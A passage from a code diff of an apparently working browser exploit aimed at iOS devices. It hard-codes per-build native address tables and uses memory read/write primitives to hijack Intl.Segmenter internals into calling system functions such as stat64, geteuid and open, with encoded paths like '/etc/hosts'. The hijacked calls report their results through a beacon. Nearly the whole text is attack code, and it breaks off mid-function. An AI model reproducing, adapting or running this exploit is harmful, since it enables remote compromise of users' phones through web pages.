@@ -6,7 +6,18 @@
 
 (function () {
   "use strict";
-  var TBL = {key: "A19 Pro|24A437", model: "", build: "24A437", stat64: {slot: 0x1e84fc308n, target: 0x237efd83cn}, geteuid: {slot: 0x1e84fc4a0n, target: 0x237efdb18n}, pf: {addr: 0x1ea09d820n, src: "DERIVED from 24A446 MEASURED 0x1ea09d830: Air live pf 0x1eba8d820 has low14 0x1820 and S is 16 KiB aligned, so static must end 0x1820 (0x1ea09d820 = 24A446-0x10); confirmed on device by the _stat64 slot gate"}, sys: {"_access": {slot: 0x1e84fc2d8n, target: 0x237efd5c4n},"_chmod": {slot: 0x271421f50n, target: 0x237f06180n},"_close": {slot: 0x271421f60n, target: 0x237ef82d8n},"_dup": {slot: 0x271421f88n, target: 0x237efe238n},"_fchmod": {slot: 0x1e84fc3f8n, target: 0x237effbf4n},"_fcntl": {slot: 0x1e84fc350n, target: 0x237efcbd0n},"_fsctl": {slot: 0x271422000n, target: 0x237f00358n},"_fstat64": {slot: 0x1e84fc320n, target: 0x237ef83d4n},"_fstatfs": {slot: 0x271422028n, target: 0x237efdc28n},"_fsync": {slot: 0x271422038n, target: 0x237eff264n},"_ftruncate": {slot: 0x1e84fc338n, target: 0x237eff354n},"_getcwd": {slot: 0x1e84fc2f0n, target: 0x187f15f94n},"_getegid": {slot: 0x271421db8n, target: 0x237efdd1cn},"_geteuid": {slot: 0x1e84fc4a0n, target: 0x237efdb18n},"_geteuid2": {slot: 0x271421db0n, target: 0x237efdb18n},"_getgid": {slot: 0x271421dc0n, target: 0x237f0431cn},"_getuid": {slot: 0x271421dd8n, target: 0x237efdee8n},"_lseek": {slot: 0x271422088n, target: 0x237ef83a4n},"_lstat64": {slot: 0x1e84fc530n, target: 0x237efd61cn},"_mkdir": {slot: 0x1e84fc458n, target: 0x237efd438n},"_mkdtemp": {slot: 0x2714220a8n, target: 0x187f2091cn},"_mkpath_np": {slot: 0x2714220b0n, target: 0x187f1c9f0n},"_mkstemp": {slot: 0x2714220b8n, target: 0x187f15254n},"_notify_get_state": {slot: 0x271421eb8n, target: 0x2c349b7d0n},"_notify_post": {slot: 0x271421ea0n, target: 0x2c349a6b8n},"_notify_register_check": {slot: 0x271421ea8n, target: 0x2c349bfdcn},"_notify_set_state": {slot: 0x271421ec0n, target: 0x2c349aeacn},"_open": {slot: 0x2714220c8n, target: 0x237efd758n},"_read": {slot: 0x1e84fc368n, target: 0x237efcee0n},"_readdir": {slot: 0x271422100n, target: 0x187f04880n},"_readlink": {slot: 0x1e84fc518n, target: 0x237efca70n},"_rename": {slot: 0x271422140n, target: 0x237efc47cn},"_rmdir": {slot: 0x1e84fc470n, target: 0x237efcb20n},"_stat64": {slot: 0x1e84fc308n, target: 0x237efd83cn},"_statfs": {slot: 0x271422170n, target: 0x237efcb78n},"_symlink": {slot: 0x271422178n, target: 0x237f059c4n},"_umask": {slot: 0x271422180n, target: 0x237f01764n},"_unlink": {slot: 0x1e84fc428n, target: 0x237efd490n},"_write": {slot: 0x271422190n, target: 0x237efc028n},"_writev": {slot: 0x271422198n, target: 0x237efe2c0n},"pivot": {slot: 0x1eb3a9308n, target: 0x1a353425cn}}, jsc: {"dispatch": {slot: 0x1e8fdd640n, target: 0x1840a68c0n, code: 0xf9400800b40000e0n, cmask: 0xffffffffffffffffn},"invoke": {slot: 0x1ebecba28n, target: 0x1abde7cd8n, code: 0xd503237fn, cmask: 0xffffffffn},"memcopy": {slot: 0x1eadc1858n, target: 0x19b75cefcn, code: 0x15266959n, cmask: 0xffffffffn},"memfill": {slot: 0x1eadc1868n, target: 0x19b75cf00n, code: 0x15268978n, cmask: 0xffffffffn},"noop": {slot: 0x1e8fd9160n, target: 0x183efd978n, code: 0xd65f03c052800000n, cmask: 0xffffffffffffffffn}}, munmap: {slot: 0x1e84fc4d0n, target: 0x237efe344n, code: 0xa9be4ff4d503237fn, cmask: 0xffffffffffffffffn}};
+  var TBL = {key: "A19 Pro|24A437", model: "", build: "24A437", stat64: {slot: 0x1e84fc308n, target: 0x237efd83cn}, geteuid: {slot: 0x1e84fc4a0n, target: 0x237efdb18n}, pf: {addr: 0x1ea09d820n, src: "DERIVED from 24A446 MEASURED 0x1ea09d830: Air live pf 0x1eba8d820 has low14 0x1820 and S is 16 KiB aligned, so static must end 0x1820 (0x1ea09d820 = 24A446-0x10); confirmed on device by the _stat64 slot gate"}, sys: {"_access": {slot: 0x1e84fc2d8n, target: 0x237efd5c4n},"_chmod": {slot: 0x271421f50n, target: 0x237f06180n},"_close": {slot: 0x271421f60n, target: 0x237ef82d8n},"_dup": {slot: 0x271421f88n, target: 0x237efe238n},"_fchmod": {slot: 0x1e84fc3f8n, target: 0x237effbf4n},"_fcntl": {slot: 0x1e84fc350n, target: 0x237efcbd0n},"_fsctl": {slot: 0x271422000n, target: 0x237f00358n},"_fstat64": {slot: 0x1e84fc320n, target: 0x237ef83d4n},"_fstatfs": {slot: 0x271422028n, target: 0x237efdc28n},"_fsync": {slot: 0x271422038n, target: 0x237eff264n},"_ftruncate": {slot: 0x1e84fc338n, target: 0x237eff354n},"_getcwd": {slot: 0x1e84fc2f0n, target: 0x187f15f94n},"_getegid": {slot: 0x271421db8n, target: 0x237efdd1cn},"_geteuid": {slot: 0x1e84fc4a0n, target: 0x237efdb18n},"_geteuid2": {slot: 0x271421db0n, target: 0x237efdb18n},"_getgid": {slot: 0x271421dc0n, target: 0x237f0431cn},"_getuid": {slot: 0x271421dd8n, target: 0x237efdee8n},"_lseek": {slot: 0x271422088n, target: 0x237ef83a4n},"_lstat64": {slot: 0x1e84fc530n, target: 0x237efd61cn},"_mkdir": {slot: 0x1e84fc458n, target: 0x237efd438n},"_mkdtemp": {slot: 0x2714220a8n, target: 0x187f2091cn},"_mkpath_np": {slot: 0x2714220b0n, target: 0x187f1c9f0n},"_mkstemp": {slot: 0x2714220b8n, target: 0x187f15254n},"_notify_get_state": {slot: 0x271421eb8n, target: 0x2c349b7d0n},"_notify_post": {slot: 0x271421ea0n, target: 0x2c349a6b8n},"_notify_register_check": {slot: 0x271421ea8n, target: 0x2c349bfdcn},"_notify_set_state": {slot: 0x271421ec0n, target: 0x2c349aeacn},"_open": {slot: 0x2714220c8n, target: 0x237efd758n},"_read": {slot: 0x1e84fc368n, target: 0x237efcee0n},"_readdir": {slot: 0x271422100n, target: 0x187f04880n},"_readlink": {slot: 0x1e84fc518n, target: 0x237efca70n},"_rename": {slot: 0x271422140n, target: 0x237efc47cn},"_rmdir": {slot: 0x1e84fc470n, target: 0x237efcb20n},"_stat64": {slot: 0x1e84fc308n, target: 0x237efd83cn},"_statfs": {slot: 0x271422170n, target: 0x237efcb78n},"_symlink": {slot: 0x271422178n, target: 0x237f059c4n},"_umask": {slot: 0x271422180n, target: 0x237f01764n},"_unlink": {slot: 0x1e84fc428n, target: 0x237efd490n},"_write": {slot: 0x271422190n, target: 0x237efc028n},"_writev": {slot: 0x271422198n, target: 0x237efe2c0n},"pivot": {slot: 0x1eb3a9308n, target: 0x1a353425cn}}, jsc: {"dispatch": {slot: 0x1e8fdd640n, target: 0x1840a68c0n, code: 0xf9400800b40000e0n, cmask: 0xffffffffffffffffn},"invoke": {slot: 0x1ebecba28n, target: 0x1abde7cd8n, code: 0xd503237fn, cmask: 0xffffffffn},"memcopy": {slot: 0x1eadc1858n, target: 0x19b75cefcn, code: 0x15266959n, cmask: 0xffffffffn},"memfill": {slot: 0x1eadc1868n, target: 0x19b75cf00n, code: 0x15268978n, cmask: 0xffffffffn},"noop": {slot: 0x1e8fd9160n, target: 0x183efd978n, code: 0xd65f03c052800000n, cmask: 0xffffffffffffffffn}}, munmap: {slot: 0x1e84fc4d0n, target: 0x237efe344n, code: 0xa9be4ff4d503237fn, cmask: 0xffffffffffffffffn}, da: {slot: 0x1e8fe5fc8n, target: 0x184191238n, code: 0xb40000c8f9400008n, cmask: 0xffffffffffffffffn}};
+  /* Native-call extension modules (sys_extras.js) carry their own per-build
+     slot/target tables.  Admit only builds present in both places; the
+     build id is exported to the page so a module can refuse a mismatched
+     table instead of probing foreign cache addresses. */
+  var SYS_EXTRAS_TABLES = {"A19 Pro|24A437": 1, "vPhone Guava|24A437": 1, "A19 Pro|24A446": 1, "A19|24A446": 1, "A19|24A437": 1, "A19|24B156": 1, "A20|24A437": 1, "A20|24A446": 1, "A20|24A94425": 1, "A20|24B156": 1};
+  try {
+    window.__ncBuild = TBL.build || "";
+    window.__ncTableKey = TBL.key || "";
+    window.__ncSysExtrasSupported =
+      !!SYS_EXTRAS_TABLES[window.__ncTableKey];
+  } catch (e) {}
   var ROWS = [["st",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1e84fc308n+S);if(!s||(s&M)!==(0x237efd83cn+S))return J({e:'g0'});var s1=R(0x1e84fc4a0n+S);if(!s1||(s1&M)!==(0x237efdb18n+S))return J({e:'g1'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var xe='';var v=['st',st2(s,0x237efd83cn,S),gq(s),g16(s,48),st2(s1,0x237efdb18n,S),gq(s1),g16(s1,48),xe].join(':');try{window.beacon('nc/st',v)}catch(x){}return J({v:v});})();}],["rc4_ls0",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1e84fc308n+S);if(!s||(s&M)!==(0x237efd83cn+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var C=mk(1024),h=read64Any(addrof(C)+8n);if(!h)return J({e:'cb'});C.fill(f(0x61002000210061n));var T2=mk(24),B=read64Any(addrof(T2)+8n);if(!B||(B&7n)!==0n)return J({e:'bf'});var XS=('a! ').repeat(200);var it=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS)[Symbol.iterator]();var a0=addrof(it);var u=R(a0+0x10n)||0n;u+=0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn||(R(u+0x38n)&M)!==(pf&M))return J({e:'mg'});var r=1,nl=R(pf+0x18n),ti=0,tq=0n;for(;ti<14;ti++){tq=R(pf+8n*BigInt(ti));if(!tq)tq=nl;r&=V(Q+8n*BigInt(ti),tq);}T[4]=f(s);if(R(Q+0x20n)!==(s))return J({e:'tab'});var SN=0x5a5a5a5a5a5a5a5an;for(var i=0;i<18;i++){if(!V(B+8n*BigInt(i),SN))return J({e:'sf'});}r&=V(u+0x18n,0x1000000000000n);r&=V(u+0x20n,0x1n);r&=V(u+0x28n,0x8000000100000000n);r&=V(u+0x30n,h);r&=V(u+0x38n,Q);r&=V(u+0x70n,0x1n);r&=V(u+0x10n,B);r&=V(u+0x0n,0x736f682f6374652fn);r&=V(u+0x8n,0x7374n);if(r!==1)return J({e:'arm'});if(R(u)!==(0x736f682f6374652fn)||R(u+8n)!==(0x7374n))return J({e:'term'});var xe='';try{it.next();}catch(x){xe='x';}var Q0,Q6,Q10,Q12;Q0=(typeof T2[0]==='number'?X.bits(T2[0]):null),Q6=(typeof T2[6]==='number'?X.bits(T2[6]):null),Q10=(typeof T2[10]==='number'?X.bits(T2[10]):null),Q12=(typeof T2[12]==='number'?X.bits(T2[12]):null);var CH=((Q0!==SN)||(Q6!==SN)||(Q10!==SN)||(Q12!==SN))?1:0;var v=['rc4_ls0',st2(s,0x237efd83cn,S),CH,dec(CH?Q10:null),dec(CH?Q6:null),dec(CH?Q12:null),g16(CH?Q0:null,32),dec(CH?(X.bits(T2[2])&0xffffffffn):null),dec(CH?(X.bits(T2[2])>>32n):null),iso(CH?Q10:null),iso(CH?Q6:null),gq(R(u+8n)),xe].join(':');try{window.beacon('nc/rc4_ls0',v)}catch(x){}return J({v:v});})();}],["rc4_op",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x2714220c8n+S);if(!s||(s&M)!==(0x237efd758n+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var C=mk(1024),h=read64Any(addrof(C)+8n);if(!h)return J({e:'cb'});C.fill(f(0x61002000210061n));var T2=mk(24),B=read64Any(addrof(T2)+8n);if(!B||(B&7n)!==0n)return J({e:'bf'});var XS=('a! ').repeat(200);var it=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS)[Symbol.iterator]();var a0=addrof(it);var u=R(a0+0x10n)||0n;u+=0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn||(R(u+0x38n)&M)!==(pf&M))return J({e:'mg'});var r=1,nl=R(pf+0x18n),ti=0,tq=0n;for(;ti<14;ti++){tq=R(pf+8n*BigInt(ti));if(!tq)tq=nl;r&=V(Q+8n*BigInt(ti),tq);}T[4]=f(s);if(R(Q+0x20n)!==(s))return J({e:'tab'});r&=V(u+0x18n,0x1000000000000n);r&=V(u+0x20n,0x1n);r&=V(u+0x28n,0x8000000100000000n);r&=V(u+0x30n,h);r&=V(u+0x38n,Q);r&=V(u+0x70n,0x1n);r&=V(u+0x10n,0x601n);r&=V(u+0x0n,0x7266612f706d742fn);r&=V(u+0x8n,0x100n);if(r!==1)return J({e:'arm'});if(R(u)!==(0x7266612f706d742fn)||R(u+8n)!==(0x100n))return J({e:'term'});var xe='';try{it.next();}catch(x){xe='x';}var v=['rc4_op',st2(s,0x237efd758n,S),asc(R(u))+asc(R(u+8n)),g32(R(u+0x28n),0),gq(R(u+8n)),xe].join(':');try{window.beacon('nc/rc4_op',v)}catch(x){}return J({v:v});})();}],["rc4_ls1",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1e84fc308n+S);if(!s||(s&M)!==(0x237efd83cn+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var C=mk(1024),h=read64Any(addrof(C)+8n);if(!h)return J({e:'cb'});C.fill(f(0x61002000210061n));var T2=mk(24),B=read64Any(addrof(T2)+8n);if(!B||(B&7n)!==0n)return J({e:'bf'});var XS=('a! ').repeat(200);var it=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS)[Symbol.iterator]();var a0=addrof(it);var u=R(a0+0x10n)||0n;u+=0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn||(R(u+0x38n)&M)!==(pf&M))return J({e:'mg'});var r=1,nl=R(pf+0x18n),ti=0,tq=0n;for(;ti<14;ti++){tq=R(pf+8n*BigInt(ti));if(!tq)tq=nl;r&=V(Q+8n*BigInt(ti),tq);}T[4]=f(s);if(R(Q+0x20n)!==(s))return J({e:'tab'});var SN=0x5a5a5a5a5a5a5a5an;for(var i=0;i<18;i++){if(!V(B+8n*BigInt(i),SN))return J({e:'sf'});}r&=V(u+0x18n,0x1000000000000n);r&=V(u+0x20n,0x1n);r&=V(u+0x28n,0x8000000100000000n);r&=V(u+0x30n,h);r&=V(u+0x38n,Q);r&=V(u+0x70n,0x1n);r&=V(u+0x10n,B);r&=V(u+0x0n,0x736f682f6374652fn);r&=V(u+0x8n,0x7374n);if(r!==1)return J({e:'arm'});if(R(u)!==(0x736f682f6374652fn)||R(u+8n)!==(0x7374n))return J({e:'term'});var xe='';try{it.next();}catch(x){xe='x';}var Q0,Q6,Q10,Q12;Q0=(typeof T2[0]==='number'?X.bits(T2[0]):null),Q6=(typeof T2[6]==='number'?X.bits(T2[6]):null),Q10=(typeof T2[10]==='number'?X.bits(T2[10]):null),Q12=(typeof T2[12]==='number'?X.bits(T2[12]):null);var CH=((Q0!==SN)||(Q6!==SN)||(Q10!==SN)||(Q12!==SN))?1:0;var v=['rc4_ls1',st2(s,0x237efd83cn,S),CH,dec(CH?Q10:null),dec(CH?Q6:null),dec(CH?Q12:null),g16(CH?Q0:null,32),dec(CH?(X.bits(T2[2])&0xffffffffn):null),dec(CH?(X.bits(T2[2])>>32n):null),iso(CH?Q10:null),iso(CH?Q6:null),gq(R(u+8n)),xe].join(':');try{window.beacon('nc/rc4_ls1',v)}catch(x){}return J({v:v});})();}],["euid",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1e84fc4a0n+S);if(!s||(s&M)!==(0x237efdb18n+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var XS=('a! ').repeat(200);var sg=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS);var bi=R(addrof(sg)+0x10n)||0n,c1=bi+0x88n,q1=R(c1)||0n,c2=q1&M;var m1=g32(q1,0),p1=(R(c1+0x38n)&M)===(pf&M)?1:0,l1=g32(R(c1+0x10n),0),s1=g32(R(c1+0x20n),0),a1=g32(R(c1+0x70n),0);var m2='n',p2=0,l2='n',s2='n',a2='n',u=null,ck=0;if(c2>0x100000000n&&c2<0x1000000000000n&&!(c2&7n)){m2=g32(R(q1),0);p2=(R(q1+0x38n)&M)===(pf&M)?1:0;l2=g32(R(q1+0x10n),0);s2=g32(R(q1+0x20n),0);a2=g32(R(q1+0x70n),0);if(m2==='345ad82c'&&p2===1&&s2==='0'&&l2!=='n'&&l2!=='0'){u=q1;ck=2;}}if(!u&&m1==='345ad82c'&&p1===1&&s1==='0'&&l1!=='n'&&l1!=='0'){u=c1;ck=1;}try{sg.containing(0);}catch(x){}var of0=0,of=0,oq=0,nil=0,ck2=0,xe='',il1=0,il2=0,hd='';if(!u){var v=['euid',st2(s,0x237efdb18n,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/euid',v)}catch(x){}return J({v:v});}var nl=R(pf+24n),ac=R(pf+32n),r=1;r=r&&V(Q+24n,nl)&&(il1=1);r=r&&V(Q+32n,ac)&&(il1=2);r=r&&V(Q+64n,s)&&(il1=3);r=r&&V(Q+0x50n,nl)&&(il1=4);r=r&&V(u+0x18n,0xc000000000000000n)&&(il1=5);r=r&&V(u+0x38n,Q)&&(il1=6);r=r&&V(Q+0x48n,s)&&(il1=7);var pd=R(bi+0x148n);il2=gq(pd);hd=gq(R(bi+0x140n));r=pd?r&V(pd+0x18n,0x1f5n):0;if(r===1){of0=g32(R(u+0x28n),0);nil=g32(R(u+0x18n),32);try{window.beacon('nc/euid.p',[ck,of0,nil].join(':'))}catch(x){}try{sg.containing(0);sg.containing(0);}catch(x){xe='x';}of=g32(R(u+0x28n),0);oq=gq(R(u+0x28n));nil=g32(R(u+0x18n),32);}v=['euid',st2(s,0x237efdb18n,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/euid',v)}catch(x){}return J({v:v});})();}],["id_e2",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x271421db0n+S);if(!s||(s&M)!==(0x237efdb18n+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var XS=('a! ').repeat(200);var sg=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS);var bi=R(addrof(sg)+0x10n)||0n,c1=bi+0x88n,q1=R(c1)||0n,c2=q1&M;var m1=g32(q1,0),p1=(R(c1+0x38n)&M)===(pf&M)?1:0,l1=g32(R(c1+0x10n),0),s1=g32(R(c1+0x20n),0),a1=g32(R(c1+0x70n),0);var m2='n',p2=0,l2='n',s2='n',a2='n',u=null,ck=0;if(c2>0x100000000n&&c2<0x1000000000000n&&!(c2&7n)){m2=g32(R(q1),0);p2=(R(q1+0x38n)&M)===(pf&M)?1:0;l2=g32(R(q1+0x10n),0);s2=g32(R(q1+0x20n),0);a2=g32(R(q1+0x70n),0);if(m2==='345ad82c'&&p2===1&&s2==='0'&&l2!=='n'&&l2!=='0'){u=q1;ck=2;}}if(!u&&m1==='345ad82c'&&p1===1&&s1==='0'&&l1!=='n'&&l1!=='0'){u=c1;ck=1;}try{sg.containing(0);}catch(x){}var of0=0,of=0,oq=0,nil=0,ck2=0,xe='',il1=0,il2=0,hd='';if(!u){var v=['id_e2',st2(s,0x237efdb18n,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/id_e2',v)}catch(x){}return J({v:v});}var nl=R(pf+24n),ac=R(pf+32n),r=1;r=r&&V(Q+24n,nl)&&(il1=1);r=r&&V(Q+32n,ac)&&(il1=2);r=r&&V(Q+64n,s)&&(il1=3);r=r&&V(Q+0x50n,nl)&&(il1=4);r=r&&V(u+0x18n,0xc000000000000000n)&&(il1=5);r=r&&V(u+0x38n,Q)&&(il1=6);r=r&&V(Q+0x48n,s)&&(il1=7);var pd=R(bi+0x148n);il2=gq(pd);hd=gq(R(bi+0x140n));r=pd?r&V(pd+0x18n,0x1f5n):0;if(r===1){of0=g32(R(u+0x28n),0);nil=g32(R(u+0x18n),32);try{window.beacon('nc/id_e2.p',[ck,of0,nil].join(':'))}catch(x){}try{sg.containing(0);sg.containing(0);}catch(x){xe='x';}of=g32(R(u+0x28n),0);oq=gq(R(u+0x28n));nil=g32(R(u+0x18n),32);}v=['id_e2',st2(s,0x237efdb18n,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/id_e2',v)}catch(x){}return J({v:v});})();}],["id_u",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x271421dd8n+S);if(!s||(s&M)!==(0x237efdee8n+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var XS=('a! ').repeat(200);var sg=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS);var bi=R(addrof(sg)+0x10n)||0n,c1=bi+0x88n,q1=R(c1)||0n,c2=q1&M;var m1=g32(q1,0),p1=(R(c1+0x38n)&M)===(pf&M)?1:0,l1=g32(R(c1+0x10n),0),s1=g32(R(c1+0x20n),0),a1=g32(R(c1+0x70n),0);var m2='n',p2=0,l2='n',s2='n',a2='n',u=null,ck=0;if(c2>0x100000000n&&c2<0x1000000000000n&&!(c2&7n)){m2=g32(R(q1),0);p2=(R(q1+0x38n)&M)===(pf&M)?1:0;l2=g32(R(q1+0x10n),0);s2=g32(R(q1+0x20n),0);a2=g32(R(q1+0x70n),0);if(m2==='345ad82c'&&p2===1&&s2==='0'&&l2!=='n'&&l2!=='0'){u=q1;ck=2;}}if(!u&&m1==='345ad82c'&&p1===1&&s1==='0'&&l1!=='n'&&l1!=='0'){u=c1;ck=1;}try{sg.containing(0);}catch(x){}var of0=0,of=0,oq=0,nil=0,ck2=0,xe='',il1=0,il2=0,hd='';if(!u){var v=['id_u',st2(s,0x237efdee8n,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/id_u',v)}catch(x){}return J({v:v});}var nl=R(pf+24n),ac=R(pf+32n),r=1;r=r&&V(Q+24n,nl)&&(il1=1);r=r&&V(Q+32n,ac)&&(il1=2);r=r&&V(Q+64n,s)&&(il1=3);r=r&&V(Q+0x50n,nl)&&(il1=4);r=r&&V(u+0x18n,0xc000000000000000n)&&(il1=5);r=r&&V(u+0x38n,Q)&&(il1=6);r=r&&V(Q+0x48n,s)&&(il1=7);var pd=R(bi+0x148n);il2=gq(pd);hd=gq(R(bi+0x140n));r=pd?r&V(pd+0x18n,0x1f5n):0;if(r===1){of0=g32(R(u+0x28n),0);nil=g32(R(u+0x18n),32);try{window.beacon('nc/id_u.p',[ck,of0,nil].join(':'))}catch(x){}try{sg.containing(0);sg.containing(0);}catch(x){xe='x';}of=g32(R(u+0x28n),0);oq=gq(R(u+0x28n));nil=g32(R(u+0x18n),32);}v=['id_u',st2(s,0x237efdee8n,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/id_u',v)}catch(x){}return J({v:v});})();}],["id_g",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x271421dc0n+S);if(!s||(s&M)!==(0x237f0431cn+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var XS=('a! ').repeat(200);var sg=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS);var bi=R(addrof(sg)+0x10n)||0n,c1=bi+0x88n,q1=R(c1)||0n,c2=q1&M;var m1=g32(q1,0),p1=(R(c1+0x38n)&M)===(pf&M)?1:0,l1=g32(R(c1+0x10n),0),s1=g32(R(c1+0x20n),0),a1=g32(R(c1+0x70n),0);var m2='n',p2=0,l2='n',s2='n',a2='n',u=null,ck=0;if(c2>0x100000000n&&c2<0x1000000000000n&&!(c2&7n)){m2=g32(R(q1),0);p2=(R(q1+0x38n)&M)===(pf&M)?1:0;l2=g32(R(q1+0x10n),0);s2=g32(R(q1+0x20n),0);a2=g32(R(q1+0x70n),0);if(m2==='345ad82c'&&p2===1&&s2==='0'&&l2!=='n'&&l2!=='0'){u=q1;ck=2;}}if(!u&&m1==='345ad82c'&&p1===1&&s1==='0'&&l1!=='n'&&l1!=='0'){u=c1;ck=1;}try{sg.containing(0);}catch(x){}var of0=0,of=0,oq=0,nil=0,ck2=0,xe='',il1=0,il2=0,hd='';if(!u){var v=['id_g',st2(s,0x237f0431cn,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/id_g',v)}catch(x){}return J({v:v});}var nl=R(pf+24n),ac=R(pf+32n),r=1;r=r&&V(Q+24n,nl)&&(il1=1);r=r&&V(Q+32n,ac)&&(il1=2);r=r&&V(Q+64n,s)&&(il1=3);r=r&&V(Q+0x50n,nl)&&(il1=4);r=r&&V(u+0x18n,0xc000000000000000n)&&(il1=5);r=r&&V(u+0x38n,Q)&&(il1=6);r=r&&V(Q+0x48n,s)&&(il1=7);var pd=R(bi+0x148n);il2=gq(pd);hd=gq(R(bi+0x140n));r=pd?r&V(pd+0x18n,0x1f5n):0;if(r===1){of0=g32(R(u+0x28n),0);nil=g32(R(u+0x18n),32);try{window.beacon('nc/id_g.p',[ck,of0,nil].join(':'))}catch(x){}try{sg.containing(0);sg.containing(0);}catch(x){xe='x';}of=g32(R(u+0x28n),0);oq=gq(R(u+0x28n));nil=g32(R(u+0x18n),32);}v=['id_g',st2(s,0x237f0431cn,S),ck,ck2,of0,of,oq,nil,m1,p1,l1,s1,a1,m2,p2,l2,s2,a2,il1,il2,hd,xe].join(':');try{window.beacon('nc/id_g',v)}catch(x){}return J({v:v});})();}],["id_eg",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x271421db8n+S);if(!s||(s&M)!==(0x237efdd1cn+S))return J({e:'g0'});var X=window.NCX;if(!X)return J({e:'nx'});var f=X.f,V=X.V,mk=X.mk,g16=X.g16,g32=X.g32,gq=X.gq,dec=X.dec,st2=X.st2,asc=X.asc,iso=X.iso;var XS=('a! ').repeat(200);var sg=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS);var 